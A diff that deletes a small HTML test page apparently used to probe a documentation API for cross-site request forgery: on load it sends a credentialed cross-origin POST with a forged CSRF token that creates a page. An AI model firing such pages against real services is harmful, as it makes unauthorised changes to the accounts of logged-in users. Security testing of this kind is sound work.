@@ -1,9 +1,0 @@
-<!doctype html><meta charset="utf-8"><title>ApisV1 fetch with X-Csrf-Token foreign value W77</title>
-<body>fetch token wrong
-<script>
-fetch("https://docs.superhuman.com/apis/v1/docs/hbeaHF-SsW/pages", {
-  method: "POST", credentials: "include", mode: "cors",
-  headers: {"Content-Type": "application/json", "X-Csrf-Token": "74588dCSRFATTACK"},
-  body: JSON.stringify({name: "74588d-csrf-apisv1-xfetch2"})
-}).then(r=>r.text()).then(t=>document.title="resp "+t.slice(0,80)).catch(e=>document.title="err "+e);
-</script></body>
